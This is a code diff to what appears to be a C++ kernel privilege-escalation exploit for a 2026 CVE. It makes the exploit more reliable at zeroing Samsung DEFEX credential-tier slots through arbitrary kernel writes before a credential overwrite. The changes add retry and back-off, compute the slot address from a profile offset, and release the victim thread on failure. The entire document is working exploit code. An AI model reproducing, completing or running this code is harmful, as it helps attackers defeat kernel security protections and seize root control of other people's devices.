@@ -282,8 +282,12 @@ namespace ghostlock::session::backend {
                 if (static_cast<memory::WriteMode>(mode) == memory::WriteMode::Credential) {
                     if (!M::w2_fast_repair_prebuild(session)) return false;
                 }
-                if (pre_write != nullptr) {
-                    (void) pre_write(context);
+                if (pre_write != nullptr && pre_write(context) == 0) {
+                    support::discard_prebuilt_page();
+                    pr_warning("[T+%.0fms] %s attempt %u: pre-write step failed; "
+                               "backing off\n", attack::timer_ms(), stage, attempt);
+                    usleep(100000);
+                    continue;
                 }
                 Status routed = Cve2026_43499Policy::template attack_write<M>(session, request, stage);
                 if (!routed) {
@@ -2460,33 +2464,57 @@ namespace ghostlock::session::backend {
 
         /* Arm the victim spin FIRST (so sched_setaffinity/sigprocmask finish),
          * then clear DEFEX tier1[tgid] while the victim is in pure userspace
-         * spin. Runs on every W2 attempt so retries also re-clear tier1. */
+         * spin. Runs on every W2 attempt so retries also re-clear tier1.
+         *
+         * The slot is resolved from the profile's `defex_creds_hash` image
+         * offset (tier1 = creds_hash + 0x40000) so the image base comes from
+         * one place. Returns 0 when the slot could not be cleared; the caller
+         * must not proceed to the cred write with the stored credential still
+         * populated, or DEFEX kills the victim on its next hooked syscall.
+         *
+         * The victim spin is released before every failure return: retrying
+         * while it is still armed would park a SCHED_IDLE task on a pinned CPU
+         * for the rest of the attempt ladder. */
         template <class M>
         int32_t w2_arm_and_clear_defex(void *context) {
-            if (!victim::arm_w2_spin(context)) return 0;
             auto *stage = static_cast<victim::w2_stage_context *>(context);
-            if (stage->victim_dead) return 0;
+            const uintptr_t creds_hash =
+                    ghostlock::profile::defex_creds_hash_image();
+            if (creds_hash == 0) return 0;
 
-            constexpr uintptr_t kDefexTier1Base = 0xffffffc00a402538ULL;
+            constexpr uintptr_t kDefexTier1Delta = 0x40000ULL;
             constexpr uint32_t kDefexTier1Max = 0x8000u;
             const pid_t tgid = stage->pipes.child();
-            if (tgid > 0 && static_cast<uint32_t>(tgid) <= kDefexTier1Max) {
-                const uintptr_t slot =
-                    kDefexTier1Base + (static_cast<uint64_t>(tgid) << 3);
-                const uintptr_t target = g_exploit_session.addresses.data_alias(slot);
-                if (target) {
-                    pr_info("W1d: clearing DEFEX tier1 slot=0x%016zx (alias=0x%016zx) for tgid=%d\n",
-                            slot, target, tgid);
-                    const auto req = memory::WriteRequest::make(
-                        target, memory::WriteMode::Zero, /*leaf=*/1);
-                    if (!Cve2026_43499Policy::template attack_write<M>(
-                            g_exploit_session, req, "W1d: defex_creds_tier1")) {
-                        pr_warning("W1d: defex_creds_tier1 write failed\n");
-                    } else {
-                        attack::timer_mark("Write 1d complete");
-                    }
-                }
+            if (tgid <= 0 || static_cast<uint32_t>(tgid) > kDefexTier1Max) {
+                pr_warning("W1d: tgid=%d outside DEFEX tier1 range; slot not cleared\n",
+                        tgid);
+                return 0;
             }
+            const uintptr_t slot = creds_hash + kDefexTier1Delta +
+                    (static_cast<uint64_t>(tgid) << 3);
+            const uintptr_t target = g_exploit_session.addresses.data_alias(slot);
+            if (!target) {
+                pr_warning("W1d: tier1 slot 0x%016zx (tgid=%d) has no direct-map "
+                           "alias; slot not cleared\n", slot, tgid);
+                return 0;
+            }
+
+            if (!victim::arm_w2_spin(context)) return 0;
+            if (stage->victim_dead) return 0;
+
+            pr_info("W1d: clearing DEFEX tier1 slot=0x%016zx (alias=0x%016zx) for tgid=%d\n",
+                    slot, target, tgid);
+            const auto req = memory::WriteRequest::make(
+                target, memory::WriteMode::Zero, /*leaf=*/1);
+            if (!Cve2026_43499Policy::template attack_write<M>(
+                    g_exploit_session, req, "W1d: defex_creds_tier1")) {
+                pr_warning("W1d: defex_creds_tier1 write failed\n");
+                victim::release_victim_spin(*stage);
+                return 0;
+            }
+            /* A blind leaf store: the victim cannot read its own slot back
+             * without another hooked syscall, so this records submission. */
+            attack::timer_mark("Write 1d submitted");
             return 1;
         }
 
